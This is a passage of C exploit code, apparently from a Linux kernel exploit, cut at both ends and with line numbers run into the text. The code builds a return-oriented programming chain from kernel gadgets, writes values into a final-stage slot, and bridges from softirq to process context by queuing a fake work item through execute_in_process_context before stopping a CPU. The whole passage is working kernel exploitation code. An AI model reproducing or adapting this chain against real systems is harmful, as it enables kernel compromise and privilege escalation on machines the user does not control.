jmp_self;308    ctx[rop++] = write_qword_rax_plus_c0_rdx_ret;309    ctx[rop++] = pop_rax_pop_rdx_ret;310    ctx[rop++] = final_stage_slot_base + 0x110;311    ctx[rop++] = 0x0;312    ctx[rop++] = write_qword_rax_plus_c0_rdx_ret;313    ctx[rop++] = pop_rax_pop_rdx_ret;314    ctx[rop++] = final_stage_slot_base + 0x118;315    ctx[rop++] = jmp_self;316    ctx[rop++] = write_qword_rax_plus_c0_rdx_ret;317
+318    // Softirq -> process-context bridge:319    //   rsi = fake work item320    //   rdi = CPU0321    //   execute_in_process_context+0x48 loads system_wq and calls queue_work_on()322    //   then stop CPU1 so CPU0 can run the queued kworker path323    ctx[rop++] = pop_rsi_pop_rdi_ret;324    ctx[rop++] = work_base;325    ctx[rop++] = 0x0;326    ctx[rop++] = execute_in_process_context_queue;327    // Queue onto CPU0 and then stop CPU1 without re-enabling interrupts.328    ctx[rop++] = pop_rdx_pop_rdi_ret;329    ctx[rop++] = 0x0;330    ctx[rop++] = 0x0;331    ctx[rop++] = stop_this_cpu;332}
+```
